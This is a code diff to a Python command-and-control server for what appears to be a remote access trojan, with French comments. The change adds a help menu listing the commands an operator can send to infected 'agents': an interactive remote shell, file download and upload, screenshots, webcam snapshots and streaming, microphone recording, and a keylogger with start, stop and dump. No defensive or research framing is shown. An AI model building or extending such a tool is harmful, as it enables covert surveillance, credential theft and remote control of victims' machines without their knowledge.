@@ -44,12 +44,35 @@ def accept_loop(server_sock: socket.socket) -> None:
             logger.warning("impossible d'accepter les connecions des agents")
             break
 
+def show_help() -> None:
+    """Affiche l'aide des commandes du serveur et des agents."""
+    aide = """
+=== Commandes serveur ===
+  list                         : Affiche les agents connectés
+  interact agent <id>          : Ouvre une session avec l'agent <id>
+  help                         : Affiche ce menu d'aide
+  exit                         : Arrête le serveur
+
+=== Commandes agent (une fois connecté) ===
+  shell                        : Ouvre un shell interractif
+  download <distant>           : Télécharge un fichier depuis l'agent
+  upload <local> <distant>     : Envoie un fichier vers l'agent
+  screenshot                   : Capture l'écran de l'agent
+  webcam_snapshot              : Prend une photo avec la webcam
+  webcam_stream                : Lance le flux vidéo webcam ('q' pour quitter)
+  record_audio <secondes>      : Enregistre le micro de l'agent
+  keylogger start|stop|dump    : Contrôle le keylogger
+  shutdown                     : Ferme la session et arrête l'agent
+"""
+    print(aide)
 
 def command_loop(server_sock: socket.socket) -> None:
     """Tourne dans le thread principal pour lire tes commandes."""
     global running
     while running:
         cmd = input("server> ").strip().lower().split(" ")
+        if cmd[0] == "help":
+            show_help()
         if cmd[0] == "list":
             with agents_lock:
                 if not agents:
@@ -77,7 +100,7 @@ def command_loop(server_sock: socket.socket) -> None:
             continue
 
         else:
-            logger.warning(f"Commande inconnue : {' '.join(cmd)} (commandes : list, exit)")
+            logger.warning(f"Commande inconnue : {' '.join(cmd)} (tapez 'help' pour voir les commandes)")
 
 
 def handle_agent(aid: int, connection: socket.socket, address: tuple[str, int]) -> None:
